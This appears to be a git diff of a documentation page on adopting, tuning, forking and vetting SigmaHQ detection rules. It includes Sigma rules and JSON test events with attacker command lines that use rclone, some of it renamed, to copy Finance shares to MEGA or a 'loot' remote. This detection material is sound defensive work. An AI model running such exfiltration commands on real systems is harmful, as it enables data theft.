@@ -1,22 +1,44 @@
 ---
 icon: book
 title: Rule packs
-description: Start from a pinned SigmaHQ package, tune it with filters, and vet every rule from anywhere else.
-badges: ["SigmaHQ", "releases", "filters", "vetting"]
+description: Start from a pinned SigmaHQ package, tune and fork it in git, promote rules by status, and vet every rule from anywhere else.
+badges: ["SigmaHQ", "releases", "filters", "status", "vetting"]
 ---
 
-The [SigmaHQ repository](https://github.com/SigmaHQ/sigma) holds more than 3,000 rules, and if you import the whole repository, you'll bury your alert queue fast. A rule that's quiet in one network can fire hundreds of times a day in the next over a single management tool. You're better off starting small, with SigmaHQ's release packages tuned without editing them, and putting every rule from anywhere else through the same tests before it can page anyone.
+The [SigmaHQ repository](https://github.com/SigmaHQ/sigma) holds more than 3,000 rules, and a rule that's quiet in one network can fire hundreds of times a day in the next over a single management tool. Start with a release package in git, tune it without editing it, and put every rule from anywhere else through the same tests before it can page anyone.
 
 > [!TIP] Do this
-> 1. Download `sigma_core.zip` from the [latest release](https://github.com/SigmaHQ/sigma/releases/latest), or pin the repository at a release tag.
-> 2. Drop the rules whose log source you do not collect.
-> 3. In CI, convert every rule without `-s` so a broken rule fails the build, then build the deployable set with the [status gate](#build-your-own-gate) and `-s`.
-> 4. Tune with [filter files](/docs/pipelines/filters) that name upstream rules by `id`. Don't edit an upstream rule.
-> 5. Before adopting any other rule, search SigmaHQ for the same behaviour.
+> 1. Pin `sigma_core.zip` from the [latest release](https://github.com/SigmaHQ/sigma/releases/latest) in `rules/upstream/`, minus log sources you don't collect, and leave its files unedited.
+> 2. Gate every pull request on `sigma check --fail-on-issues` and the tests in [Testing in CI](/docs/ci).
+> 3. Build a shadow set below `test` and a production set from `test` up with the [status gate](#build-your-own-gate).
+> 4. Tune with [filter files](/docs/pipelines/filters) that name rules by `id`. Fork with a new `id` and `related: type: derived`.
+> 5. Before each upgrade, look up every newly deprecated `id` in `filters/` and `rules/local/`.
+> 6. Search SigmaHQ before adopting a rule from anywhere else.
+
+## Repository layout
+
+Upstream rules change when you upgrade, your own rules when your team tunes them, and filters and pipelines when your environment changes. Separate folders show a reviewer which kind of change a pull request makes.
+
+```text
+detections/
+├── rules/
+│   ├── upstream/          # SigmaHQ release, never edited by hand
+│   └── local/             # your own rules and forks of upstream rules
+├── filters/               # environment exclusions, one file per tool or team
+├── pipelines/             # field mappings, scoping and the production gate
+├── tests/
+│   ├── attacks/           # <rule file name>.jsonl, every line must match
+│   └── benign/            # one file per log source, no rule may match
+├── scripts/               # check_filters.py, deprecation checks and similar
+└── .github/
+    └── CODEOWNERS         # who reviews which folder
+```
+
+Exclusions go in `filters/` and changed logic in a [fork](#forking-an-upstream-rule), so an upgrade replaces one folder. [Testing in CI](/docs/ci) has the workflow for this layout, the same model as [Splunk](/docs/splunk)'s [security_content](https://github.com/splunk/security_content) with its [attack_data](https://github.com/splunk/attack_data) recordings.
 
 ## SigmaHQ folders and fields
 
-Before you pick a package, it's best to know how SigmaHQ labels its rules. The folder a rule sits in tells you how it's meant to be used.
+A SigmaHQ rule's folder tells you how it's meant to be used.
 
 | Folder | What it holds | Alert on it? |
 | --- | --- | --- |
@@ -24,13 +46,13 @@ Before you pick a package, it's best to know how SigmaHQ labels its rules. The f
 | `rules-emerging-threats/` | Specific exploits, malware and actors, filed by year | Yes, with review |
 | `rules-threat-hunting/` | Broad hunting leads, mostly `low` and `medium` | No, run them as scheduled hunts |
 | `rules-placeholder/` | Templates such as `%Administrators%`, filled in at conversion | Only after you supply the values |
-| `deprecated/`, `unsupported/` | Replaced rules, and rules that cannot run as written | No |
+| `deprecated/`, `unsupported/` | Replaced rules, and rules that can't run as written | No |
 
-`status` says how much a rule has been tested (`experimental`, `test`, `stable`), and every new rule starts as `experimental`. `level` runs from `informational` to `critical`, and the [specification](https://github.com/SigmaHQ/sigma-specification/blob/main/specification/sigma-rules-specification.md#level) says `high` and `critical` matches should get an immediate review.
+The [specification](https://github.com/SigmaHQ/sigma-specification/blob/main/specification/sigma-rules-specification.md#status) defines `status` as `experimental` (could be noisy), `test` (mostly stable) or `stable` (fit for production), plus `deprecated` and `unsupported`. New SigmaHQ rules start as `experimental`, and a [script](https://github.com/SigmaHQ/sigma/blob/master/tests/promote_rules_status.py) promotes them to `test` after 300 days without a change. `level` runs from `informational` to `critical`.
 
 ## Release packages
 
-SigmaHQ cuts a release every one to three months, tagged `rYYYY-MM-DD`, and each release carries five ZIP files built from those status and level values.
+SigmaHQ cuts a release every one to three months, tagged `rYYYY-MM-DD`, with five ZIP files built from those status and level values.
 
 | Package | Status | Level | Folders |
 | --- | --- | --- | --- |
@@ -40,33 +62,26 @@ SigmaHQ cuts a release every one to three months, tagged `rYYYY-MM-DD`, and each
 | Emerging threats add-on | `experimental` and up | `medium` and up | `rules-emerging-threats/` |
 | All rules | `experimental` and up | `medium` and up | both |
 
-The files are `sigma_core.zip`, `sigma_core+.zip`, `sigma_core++.zip`, `sigma_emerging_threats_addon.zip` and `sigma_all_rules.zip`. No package holds `low` or `informational` rules, or the hunting and placeholder folders. The [package notes](https://github.com/SigmaHQ/sigma/blob/master/Releases.md) advise you not to alert on anything outside them. They also call Core's status "testing", but the value in rules and scripts is `test`.
+The files are `sigma_core.zip`, `sigma_core+.zip`, `sigma_core++.zip`, `sigma_emerging_threats_addon.zip` and `sigma_all_rules.zip`. No package holds `low` or `informational` rules or the hunting and placeholder folders, and the [package notes](https://github.com/SigmaHQ/sigma/blob/master/Releases.md) advise against alerting on anything outside them.
 
 ## Choose a starting pack
 
-Start with Core alone. A Core deployment with a manageable queue proves that your [log sources](/docs/sources), mappings and pipelines work, whereas a Core+ deployment with 400 alerts on day one proves nothing, because mapping bugs and noisy rules look the same in the queue.
-
-Before converting anything, drop the rules for log sources you don't collect. A `registry_set` rule converts without error against an index with no registry events, and then sits in your coverage report while matching nothing. Leave those folders out when you unzip the package. Without Sysmon registry events, for example:
+Start with Core alone. A quiet Core deployment proves your [log sources](/docs/sources), mappings and pipelines work, while Core+ with 400 alerts on day one proves nothing, because mapping bugs and noisy rules look the same in the queue. Drop rules for log sources you don't collect, since a `registry_set` rule converts fine against an index with no registry events and then counts as coverage while matching nothing. Leave those folders out when you unzip.
 
 ```bash
 unzip sigma_core.zip -x 'rules/windows/registry/*' -d rules/upstream
 ```
 
-Before you enable a rule, check SigmaHQ's own list of rules that fire on clean Windows. Its [Goodlog Tests](https://github.com/SigmaHQ/sigma/blob/master/.github/workflows/goodlog-tests.yml) workflow runs every Windows rule against Nextron's baseline event logs, and [known-FPs.csv](https://github.com/SigmaHQ/sigma/blob/master/.github/workflows/known-FPs.csv) records the matches the maintainers accept, about 85 rows of rule ID and matching string. A rule on that list fires on a stock install already, so give it a filter or a lower level before it reaches your queue.
+SigmaHQ's [Goodlog Tests](https://github.com/SigmaHQ/sigma/blob/master/.github/workflows/goodlog-tests.yml) run every Windows rule against Nextron's baseline event logs, and [known-FPs.csv](https://github.com/SigmaHQ/sigma/blob/master/.github/workflows/known-FPs.csv) lists about 85 accepted matches. A rule on that list fires on a stock install, so filter it or lower its level first.
 
 > [!FIELD] CISA and FBI, 2023
-> In the Storm-0558 intrusion, a US agency caught the attacker through Exchange Online `MailItemsAccessed` audit events, which then needed a premium licence. [Advisory AA23-193A](https://www.cisa.gov/news-events/cybersecurity-advisories/aa23-193a) knew of no other log that would have caught it. Check what your licences and audit settings produce before you count a rule as coverage.
+> In the Storm-0558 intrusion, a US agency caught the attacker through Exchange Online `MailItemsAccessed` audit events, which then needed a premium licence, and [Advisory AA23-193A](https://www.cisa.gov/news-events/cybersecurity-advisories/aa23-193a) knew of no other log that would have caught it. Check what your licences produce before you count a rule as coverage.
 
-Once Core is quiet, widen in this order, with a few weeks of tuning per step.
-
-1. **Core**, restricted to log sources you collect.
-2. **Emerging threats add-on.** These rules are narrow and matter most in the weeks after a disclosure.
-3. **Core+, one rule at a time**, each checked against a few weeks of your data.
-4. **Core++ in shadow mode only**, promoting rules once measured, as [managing detections](/docs/packs/managing) shows.
+Once Core is quiet, add the emerging threats package, whose narrow rules matter most in the weeks after a disclosure. Then add Core+ one rule at a time, and run Core++ only in [shadow mode](#promoting-by-status), with a few weeks of tuning per step.
 
 ## Build your own gate
 
-If none of the five packages fits, build your own. The packaging script takes a minimum status and level, so you can rebuild any package from a release tag.
+The packaging script takes a minimum status and level, so you can rebuild any package from a release tag. The example in the package notes uses `--min-status testing` and `--types`, which the script rejects, so copy these flags.
 
 ```bash
 git clone --branch r2026-07-01 --depth 1 https://github.com/SigmaHQ/sigma.git
@@ -76,7 +91,7 @@ python3 tests/sigma-package-release.py \
   --rule-types generic --outfile sigma-custom.zip
 ```
 
-The example in the package notes uses `--min-status testing` and `--types`, which the script rejects, so copy the flags above instead. A package only gates SigmaHQ's rules, though. A [pipeline](/docs/pipelines) can enforce the same gate at conversion time for rules from any source, including your own.
+Packages only gate SigmaHQ's rules, while a [pipeline](/docs/pipelines) enforces the same gate at conversion time for rules from any source, your own included, and a second pipeline with the opposite condition builds the shadow set from the same folder.
 
 ```yaml [pipelines/production-gate.yml]
 name: Production gate
@@ -100,22 +115,50 @@ transformations:
         value: high
 ```
 
-```bash
-sigma convert -t splunk -p splunk_windows rules/ -o /dev/null
-sigma convert -t splunk -p splunk_windows -p pipelines/production-gate.yml -s rules/
+```yaml [pipelines/shadow-only.yml]
+name: Shadow only
+priority: 10
+transformations:
+  - id: only_experimental
+    type: rule_failure
+    message: Rule is already in production
+    rule_conditions:
+      - type: rule_attribute
+        attribute: status
+        op: gte
+        value: test
 ```
 
-Your gated run needs `-s` (`--skip-unsupported`) so refused rules are listed as ignored instead of stopping the run. That flag also hides rules that fail for any other reason, so the first command converts every rule without it and fails the build on a real error, as the [pipelines page](/docs/pipelines#a-folder-of-rules) warns.
+```bash
+sigma convert -t splunk -p splunk_windows --filter filters/ rules/ -o /dev/null
+sigma convert -t splunk -p splunk_windows -p pipelines/production-gate.yml --filter filters/ -s rules/ -o build/production.conf
+sigma convert -t splunk -p splunk_windows -p pipelines/shadow-only.yml --filter filters/ -s rules/ -o build/shadow.conf
+```
+
+The gated runs need `-s` (`--skip-unsupported`) so refused rules are skipped. That flag also hides rules that fail for other reasons, so the first command converts every rule without it and fails the build on a real error, as the [pipelines page](/docs/pipelines#a-folder-of-rules) warns. Deploy `shadow.conf` as searches into a summary index and `production.conf` as alerts.
+
+## Promoting by status
+
+| Status | Meaning in your repository | Where it runs |
+| --- | --- | --- |
+| `experimental` | Tested against stored events, not yet measured on live data | Shadow mode, recorded without paging anyone |
+| `test` | At least two weeks in shadow mode, every match reviewed | Production, at its stated level |
+| `stable` | Three months in production with no logic changes or open tuning requests | Production |
+| `deprecated` | Replaced by another rule, named in `related` | Nowhere |
+
+Set a budget before you look at shadow-mode numbers. After tuning, a `high` rule should average under one alert a day across the estate, and a `medium` rule's matches should take a few minutes a day to review. A rule over budget stays in shadow mode while you add filters, becomes a scheduled hunt, or gets a lower `level`, since many upstream `medium` rules work better as investigation context.
+
+Promotion is a one-line pull request that records the shadow-mode matches, the true positives and what was tuned. Update `modified` whenever a rule's title, detection, level, log source or status changes, because deprecation checks and SigmaHQ's promotion script rely on it.
 
 ## Pin and upgrade
 
 | Method | Good for |
 | --- | --- |
-| Release ZIP unzipped into `rules/upstream/` | Small teams who want exactly what SigmaHQ curated |
+| Release ZIP unzipped into `rules/upstream/` | Small teams who want SigmaHQ's curated set |
 | Git submodule in `vendor/sigma` | `git diff` between releases and a pinned commit |
 | Sparse checkout of the folders you deploy | Large repositories that need only `rules/windows` or `rules-emerging-threats` |
 
-Whichever method you choose, pin a release tag rather than tracking `master`, so every upgrade goes through review. With a submodule:
+Pin a release tag, not `master`, so every upgrade goes through review.
 
 ```bash
 git submodule add https://github.com/SigmaHQ/sigma.git vendor/sigma
@@ -125,21 +168,42 @@ git add vendor/sigma
 git commit -m "Pin SigmaHQ rules to r2026-07-01"
 ```
 
-When a new release comes out, review the difference before you merge the upgrade.
-
 ```bash
 cd vendor/sigma
 git diff --stat r2026-04-01 r2026-07-01 -- rules/ rules-emerging-threats/
 git diff --name-status r2026-04-01 r2026-07-01 -- deprecated/
 ```
 
-Three kinds of change move your alert volume. Rules moved to `deprecated/` vanish from the packages, so find their replacements first. Rules with a new `modified` date may match more than before. Rules promoted from `experimental` to `test` enter Core or Core+ and your status gate without anyone on your team writing code. Run the new release against your stored [test events](/docs/first-rule#prove-it-with-events) before you deploy it.
+Rules with a new `modified` date may match more than before, and rules promoted to `test` enter Core and your status gate without review on your side. Run the new release against your stored [test events](/docs/introduction#prove-it-with-events) before you deploy it.
+
+Deprecated rules move to `deprecated/` with the same `id`. Their own `related` entries are inconsistent, so look the other way round, since the replacement usually lists the old rule with `type: obsolete`.
+
+```yaml [rules/upstream/windows/process_creation/proc_creation_win_nltest_recon.yml]
+title: Potential Recon Activity Via Nltest.EXE
+id: 5cc90652-4cbd-4241-aa3b-4b462fa5a248
+related:
+  - id: 410ad193-a728-4107-bc79-4419789fcbf8
+    type: similar
+  - id: 903076ff-f442-475a-b667-4f246bcc203b
+    type: similar
+  - id: 77815820-246c-47b8-9741-e0def3f57308
+    type: obsolete
+```
+
+```bash
+git -C vendor/sigma diff --name-only --diff-filter=AR r2026-04-01 r2026-07-01 -- deprecated/ |
+while read -r f; do
+  id=$(awk '/^id:/ {print $2; exit}' "vendor/sigma/$f")
+  echo "== $f $id"
+  grep -rl "$id" vendor/sigma/rules vendor/sigma/rules-emerging-threats filters/ rules/local/
+done
+```
+
+A hit under `vendor/sigma` is usually the replacement. A hit in `filters/` is an exclusion that now does nothing, without an error, and a hit in `rules/local/` is a fork that may duplicate the replacement. Deprecate your own rules the same way, and keep the file for a release or two so a search for the old `id` finds an explanation.
 
 ## Tune without editing
 
-Upgrades stay cheap only while upstream rules stay unedited. Once you do, every future release has to be merged into your copy by hand, and most teams stop upgrading soon after. Keep upstream rules byte-for-byte identical and put exceptions in [Sigma filters](/docs/pipelines/filters) that name rules by `id`.
-
-Below is SigmaHQ's `medium` PsExec rule, trimmed for space. Say your patch tool runs PsExec nightly as `svc_patch` from two servers, but you wrote the filter when only `PATCH01` existed, and `PATCH02` arrived last month.
+Once you edit an upstream rule, every release has to be merged into your copy by hand, and most teams stop upgrading soon after. Put exceptions in [Sigma filters](/docs/pipelines/filters) instead. Below is SigmaHQ's PsExec rule, trimmed. Your patch tool runs PsExec nightly as `svc_patch` from two servers, but the filter predates `PATCH02`.
 
 ```sigma live exercise targets="splunk,esql,esql@ecs_windows" focus="16-20"
 title: Psexec Execution
@@ -190,13 +254,11 @@ filter:
   condition: not selection
 ```
 
-The first two events are what the rule is for, and the renamed `svc.exe` is still caught by `OriginalFileName`. The `PATCH02` job is a **False positive** because the filter only names `PATCH01`.
-
-Before reading on, try to fix the filter so the `PATCH02` job is excluded and every other event behaves as expected. Look closely at the last event, where `svc_patch` on `PATCH01` launches PsExec from `cmd.exe` instead of the orchestrator, which is what an attacker with the stolen password would do.
+The `PATCH02` job is a **False positive**. Before reading on, try to fix the filter so it's excluded and every other event behaves as expected. Watch the last event, where `svc_patch` launches PsExec from `cmd.exe`, as an attacker with the stolen password would.
 
 ## The tuned filter
 
-You fix it by turning `Computer` into a list. A list means "any of these", while separate fields must all match, so the filter now reads "either patching server, and the patch account, and the orchestrator as parent".
+Turn `Computer` into a list. A list means "any of these", while separate fields must all match, so the filter reads "either patching server, and the patch account, and the orchestrator as parent".
 
 ```sigma live targets="splunk,esql,esql@ecs_windows" focus="16-20"
 title: Psexec Execution
@@ -249,11 +311,150 @@ filter:
   condition: not selection
 ```
 
-The upstream rule is untouched, so the next release replaces it without a merge, and your third patching server becomes a one-line pull request. After a week in production, you should sort your rules by alert count and write one filter each for the top five.
+The upstream rule is untouched, so the next release replaces it without a merge. After a week in production, sort your rules by alert count and write a filter for each of the top five.
+
+## Forking an upstream rule
+
+Fork when a filter isn't enough, for a variant upstream misses, a different level, or a field only your endpoint detection and response (EDR) agent records. The [specification](https://github.com/SigmaHQ/sigma-specification/blob/main/specification/sigma-rules-specification.md#identification) asks for a new `id` when the logic changes substantially or when both rules may stay active, and the fork points back with `related`.
+
+| `related` type | Meaning |
+| --- | --- |
+| `derived` | Derived from the referenced rule, which may stay active |
+| `obsolete` | Replaces the referenced rule, which is now retired |
+| `merged` | Merged from the referenced rules |
+| `renamed` | Previously had the referenced `id` |
+| `similar` | Related, such as the same logic on another log source |
+
+Keeping the upstream `id` is the common mistake, because filters then apply to both and the next upgrade collides with the fork. `sigma check --fail-on-issues rules/` reports it as an `IdentifierCollisionIssue`, but only when one run covers `upstream/` and `local/`.
+
+Ransomware operators often rename rclone, and NCC Group once found it as `svchost.exe`. SigmaHQ's rule catches a renamed copy only through `Description`, which this team's EDR doesn't record, so the fork adds rclone's command-line structure on any binary.
+
+```sigma live exercise targets="splunk,esql,kusto@microsoft_xdr" focus="3-5,32-41"
+title: Rclone execution, including renamed binaries
+id: 4c1e8a52-7d3b-4f60-9a2e-5b8c0d1f6e73
+related:
+  - id: e37db05d-d1f9-49c8-b464-cee1a4b11638 # PUA - Rclone Execution (SigmaHQ)
+    type: derived
+status: experimental
+description: Detects rclone, including renamed copies, by its command-line structure
+author: Contoso detection team
+date: 2026-12-18
+tags:
+  - attack.exfiltration
+  - attack.t1567.002
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  selection_specific_options:
+    CommandLine|contains|all:
+      - '--config '
+      - '--no-check-certificate '
+      - ' copy '
+  selection_rclone_img:
+    - Image|endswith: '\rclone.exe'
+    - Description: 'Rsync for cloud storage'
+  selection_rclone_cli:
+    CommandLine|contains:
+      - 'copy'
+      - 'sync'
+      - 'config'
+      - 'remote'
+      - 'mega'
+  selection_renamed_verb:
+    CommandLine|contains:
+      - ' copy '
+      - ' sync '
+  selection_renamed_flags:
+    CommandLine|contains:
+      - '--transfers'
+      - '--multi-thread-streams'
+      - '--ignore-existing'
+  condition: selection_specific_options or all of selection_rclone_*
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "An attacker runs rclone to copy the Finance share to MEGA", "Image": "C:\\Users\\Public\\rclone.exe", "CommandLine": "rclone.exe copy C:\\Shares\\Finance mega:finance --transfers 8"},
+  {"_expect": true, "_note": "An attacker runs rclone renamed as svcupd.exe to copy Finance files out", "Image": "C:\\ProgramData\\svcupd.exe", "CommandLine": "svcupd.exe copy \\\\FS01\\Finance remote:loot --config C:\\ProgramData\\rc.conf --transfers 16 --ignore-existing"},
+  {"_expect": false, "_note": "A user mirrors a data folder to a backup drive with robocopy", "Image": "C:\\Windows\\System32\\Robocopy.exe", "CommandLine": "robocopy C:\\Data D:\\Backup /MIR /MT:16"},
+  {"_expect": false, "_note": "A developer sets a global line-ending option in git", "Image": "C:\\Program Files\\Git\\cmd\\git.exe", "CommandLine": "git.exe config --global core.autocrlf true"}
+]
+```
+
+The renamed rclone event is still **Missed**, even though the new selections describe it. Before reading on, find out why, and fix the rule so the [renamed binary](/docs/deeper/renamed) is caught while `robocopy` and `git` stay quiet.
+
+## The fixed fork
+
+The condition doesn't reference the new selections, and unused selections don't appear in the converted query. `sigma check` reports this as a `DanglingDetectionIssue`. Adding `or all of selection_renamed_*` fixes it, and requiring a copy verb plus a tuning flag keeps a generic `copy` from matching.
+
+```sigma live targets="splunk,esql,kusto@microsoft_xdr" focus="41"
+title: Rclone execution, including renamed binaries
+id: 4c1e8a52-7d3b-4f60-9a2e-5b8c0d1f6e73
+related:
+  - id: e37db05d-d1f9-49c8-b464-cee1a4b11638 # PUA - Rclone Execution (SigmaHQ)
+    type: derived
+status: experimental
+description: Detects rclone, including renamed copies, by its command-line structure
+author: Contoso detection team
+date: 2026-12-18
+tags:
+  - attack.exfiltration
+  - attack.t1567.002
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  selection_specific_options:
+    CommandLine|contains|all:
+      - '--config '
+      - '--no-check-certificate '
+      - ' copy '
+  selection_rclone_img:
+    - Image|endswith: '\rclone.exe'
+    - Description: 'Rsync for cloud storage'
+  selection_rclone_cli:
+    CommandLine|contains:
+      - 'copy'
+      - 'sync'
+      - 'config'
+      - 'remote'
+      - 'mega'
+  selection_renamed_verb:
+    CommandLine|contains:
+      - ' copy '
+      - ' sync '
+  selection_renamed_flags:
+    CommandLine|contains:
+      - '--transfers'
+      - '--multi-thread-streams'
+      - '--ignore-existing'
+  condition: selection_specific_options or all of selection_rclone_* or all of selection_renamed_*
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "An attacker runs rclone to copy the Finance share to MEGA", "Image": "C:\\Users\\Public\\rclone.exe", "CommandLine": "rclone.exe copy C:\\Shares\\Finance mega:finance --transfers 8"},
+  {"_expect": true, "_note": "An attacker runs rclone renamed as svcupd.exe to copy Finance files out", "Image": "C:\\ProgramData\\svcupd.exe", "CommandLine": "svcupd.exe copy \\\\FS01\\Finance remote:loot --config C:\\ProgramData\\rc.conf --transfers 16 --ignore-existing"},
+  {"_expect": false, "_note": "A user mirrors a data folder to a backup drive with robocopy", "Image": "C:\\Windows\\System32\\Robocopy.exe", "CommandLine": "robocopy C:\\Data D:\\Backup /MIR /MT:16"},
+  {"_expect": false, "_note": "A developer sets a global line-ending option in git", "Image": "C:\\Program Files\\Git\\cmd\\git.exe", "CommandLine": "git.exe config --global core.autocrlf true"}
+]
+```
+
+If the fork matches all the events upstream does, disable the upstream rule so one event doesn't raise two alerts. If SigmaHQ accepts the improvement, delete the fork. Keep the upstream `author` and the `related` link, which covers most of what the [licence](#licences) asks.
+
+## Ownership and review
+
+Every rule needs an owner who answers when it misfires, and every change needs a reviewer who didn't write it. A `CODEOWNERS` file assigns reviewers by folder, so the detection team owns `rules/local/` and the platform team owns `pipelines/`.
+
+> [!WARNING] Filters need a second reviewer
+> Changes to `filters/` should need a second detection engineer. A careless exclusion blinds a rule without raising an error, so the rule goes quiet and looks well tuned.
+
+[Scoring rules](/docs/principles/behaviour#scoring-rules) shows where blind spots and the response go in a rule that pages someone. Filter an ATT&CK heat map by status and level so shadow rules don't count as coverage, as [Test and measure rules](/docs/principles/testing#counting-rules-with-sigma-analyze) shows.
 
 ## Other rule sources
 
-Once you go outside SigmaHQ, rule quality varies widely. A SigmaHQ rule has passed schema checks, review and tests against baseline Windows logs, while a rule from a blog post may not have run against a single event.
+A SigmaHQ rule has passed schema checks, review and tests against baseline Windows logs. A rule from a blog post may not have run against a single event.
 
 | Source | Format and quality notes |
 | --- | --- |
@@ -262,16 +463,16 @@ Once you go outside SigmaHQ, rule quality varies widely. A SigmaHQ rule has pass
 | [The DFIR Report](https://github.com/The-DFIR-Report/Sigma-Rules) | Public rules now go straight to SigmaHQ, so search there for the report's name |
 | Researcher repositories such as [mdecrevoisier/SIGMA-detection-rules](https://github.com/mdecrevoisier/SIGMA-detection-rules) | Good ideas, often older syntax and local field names |
 | Threat reports and blog posts | Written fast for one sample, rarely tested on benign data |
-| [detections.ai](https://detections.ai/) | Shared library in Sigma, KQL, SPL and YARA with an AI assistant that drafts and translates rules. Expect drafts with wrong-schema fields such as `NewProcessName` in a Sysmon rule |
+| [detections.ai](https://detections.ai/) | Shared Sigma, KQL, SPL and YARA library with an AI drafting assistant. Expect wrong-schema fields such as `NewProcessName` in a Sysmon rule |
 | [SOC Prime](https://socprime.com/) | Sigma marketplace where most rule code is Premium, so you can't read the logic before you pay |
 
-Hayabusa's copies follow the forking convention, with a new `id` and `related: type: derived` back to SigmaHQ, but they target raw Security events such as 5156 with `Application` and `%%14592`. Use them with Hayabusa. For your SIEM, convert the SigmaHQ original that `related` points to, so your filters still apply: a filter names rules by `id` and does not follow a copy.
+Hayabusa's copies follow the forking convention but target raw Security events such as 5156 with `Application` and `%%14592`. They belong in Hayabusa. For your SIEM you should convert the SigmaHQ original that `related` points to, as a filter names rules by `id` and doesn't follow a copy.
 
-Rules published with a threat report are emerging threats by nature. Run them over the last 30 to 90 days, expect to retire them within months, and generalise any that describe behaviour into a maintained rule. Whatever the source, keep a Sigma copy of each rule you adopt, because the SIEM query is build output with pipelines and filters folded in, while the Sigma rule is something two analysts can review together.
+Treat rules from a threat report as emerging threats. Run them over the last 30 to 90 days, expect to retire them within months, and generalise any that describe behaviour into a maintained rule. Keep a Sigma copy of each rule you adopt, since the SIEM query is build output that two analysts can't review.
 
 ## Vendor repositories
 
-The vendors' own repositories are a different kind of source. None of them is Sigma, but each is tested across many customers, so they're good sources of logic, exclusions and investigation notes, and you rewrite anything you keep as Sigma.
+None of the vendors' repositories is Sigma, but each is tested across many customers, so read them for logic, exclusions and investigation notes, and rewrite what you keep as Sigma.
 
 | Repository | Format | Licence | Read it for |
 | --- | --- | --- | --- |
@@ -285,24 +486,24 @@ The old [Defender hunting queries repository](https://github.com/microsoft/Micro
 
 SigmaHQ uses the [Detection Rule License 1.1](https://github.com/SigmaHQ/Detection-Rule-License), which allows commercial use with two duties. Shared rules must keep the author, a link and the licence, and alerts from the rules must keep the author. Put the rule's `author` field in your alert output and keep it when you fork.
 
-MIT and Apache 2.0 ask for the notice to travel with the content. The [Elastic License 2.0](https://github.com/elastic/detection-rules/blob/main/LICENSE.txt) forbids offering the software as a hosted or managed service, which matters to MSSPs. Commercial platforms decide whether you may publish what you unlocked. Record each rule's source and licence before you commit it.
+MIT and Apache 2.0 ask for the notice to travel with the content. The [Elastic License 2.0](https://github.com/elastic/detection-rules/blob/main/LICENSE.txt) forbids offering the software as a hosted or managed service, which matters to MSSPs. Record each rule's source and licence before you commit it.
 
 ## Vet a third-party rule
 
-1. **Search SigmaHQ first.** If a maintained rule exists, adopt it and keep the extra ideas as a fork with `related: type: derived`.
-2. **Validate it.** Run `sigma check --fail-on-issues` and `yamllint`. pySigma rejects the old `| count() by` aggregation, so rewrite it as a [correlation](https://github.com/SigmaHQ/sigma-specification/blob/main/specification/sigma-correlation-rules-specification.md). yamllint's `key-duplicates` catches a second `CommandLine|contains:` key that silently drops the first list.
-3. **Check its log source and fields.** A `pipe_created` rule needs Sysmon event 17 or 18. `NewProcessName` under `process_creation` bypasses your pipeline mapping.
-4. **Read the condition and modifiers.** Look for `1 of` where the author meant `all of`, and for path values without `|endswith`.
-5. **Attack the exclusions.** Ask whether an attacker can make their event satisfy each filter.
-6. **Check the level and false positives.** A rule that fires on every `whoami` is not `high`, and `Unknown` means the testing is yours.
-7. **Test it on events.** Keep one event it must match and one benign event from your data it must ignore.
-8. **Shadow it** against 30 days of history before it can page anyone.
+1. Search SigmaHQ first. If a maintained rule exists, adopt it and keep the extra ideas as a [fork](#forking-an-upstream-rule).
+2. Run `sigma check --fail-on-issues` and `yamllint`. pySigma rejects the old `| count() by` aggregation, so rewrite it as a [correlation](https://github.com/SigmaHQ/sigma-specification/blob/main/specification/sigma-correlation-rules-specification.md). yamllint's `key-duplicates` catches a second `CommandLine|contains:` key that silently drops the first list.
+3. Check its log source and fields. A `pipe_created` rule needs Sysmon event 17 or 18. `NewProcessName` under `process_creation` bypasses your pipeline mapping.
+4. Read the condition and modifiers. Look for `1 of` where the author meant `all of`, and for path values without `|endswith`.
+5. Attack the exclusions. Ask whether an attacker can make their event satisfy each filter.
+6. Check the level and false positives. A rule that fires on every `whoami` is not `high`, and `Unknown` means the testing is yours.
+7. Keep one event it must match and one benign event from your data it must ignore.
+8. Shadow it against 30 days of history before it can page anyone.
 
-Step 5 catches more problems than you'd expect. The Azure-Sentinel rule [CertUtil Used for File Download](https://github.com/Azure/Azure-Sentinel/blob/master/Solutions/Endpoint%20Threat%20Protection%20Essentials/Analytic%20Rules/Certutil-Download-Abuse.yaml) excludes any command line containing one of four Microsoft hosts, so an attacker URL with `download.microsoft.com` in its path is excluded too.
+For step 5, the Azure-Sentinel rule [CertUtil Used for File Download](https://github.com/Azure/Azure-Sentinel/blob/master/Solutions/Endpoint%20Threat%20Protection%20Essentials/Analytic%20Rules/Certutil-Download-Abuse.yaml) excludes any command line containing one of four Microsoft hosts, so an attacker URL with `download.microsoft.com` in its path is excluded too.
 
 ## A rule that matches nothing
 
-You'll see the steps more clearly on real mistakes. This rule circulates after phishing campaigns and looks for Office starting a script host or LOLBin, rated `high`. It converts without error, and the query looks plausible to you.
+This `high` rule circulates after phishing campaigns and looks for Office starting a script host or LOLBin. It converts without error.
 
 ```sigma live exercise targets="splunk,esql,kusto@microsoft_xdr" focus="7-15"
 title: Office application spawns script host
@@ -334,13 +535,11 @@ level: high
 ]
 ```
 
-The benign events pass, but only because the rule matches nothing, and both attacks show as **Missed**.
-
-Before reading on, try to find the bug and fix it in the editor. Compare the `ParentImage` values in the rule with the events, and recall what a field without a modifier means.
+Both attacks show as **Missed**. Before reading on, try to find the bug and fix it in the editor. Compare the `ParentImage` values in the rule with the events, and recall what a field without a modifier means.
 
 ## Fixing the modifier
 
-`ParentImage: 'winword.exe'` asks for a whole value equal to `winword.exe`, but events record the full path. You'll need `|endswith` with a leading backslash, as the `Image` list already does, since the backslash stops `excel.exe` from matching `notexcel.exe`.
+`ParentImage: 'winword.exe'` asks for a whole value equal to `winword.exe`, but events record the full path. Use `|endswith` with a leading backslash, as the `Image` list already does, so `excel.exe` doesn't match `notexcel.exe`.
 
 ```sigma live targets="splunk,esql,kusto@microsoft_xdr" focus="9-11"
 title: Office application spawns script host
@@ -372,11 +571,11 @@ level: high
 ]
 ```
 
-Sigma values are case-insensitive, so `\winword.exe` matches `WINWORD.EXE`, and the ES|QL output keeps that by wrapping the field in `to_lower`. The rule is still a narrow copy of SigmaHQ's [Suspicious Microsoft Office Child Process](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_office_susp_child_processes.yml), which also lists `msdt.exe`, the child Follina used, so you're better off adopting the maintained rule.
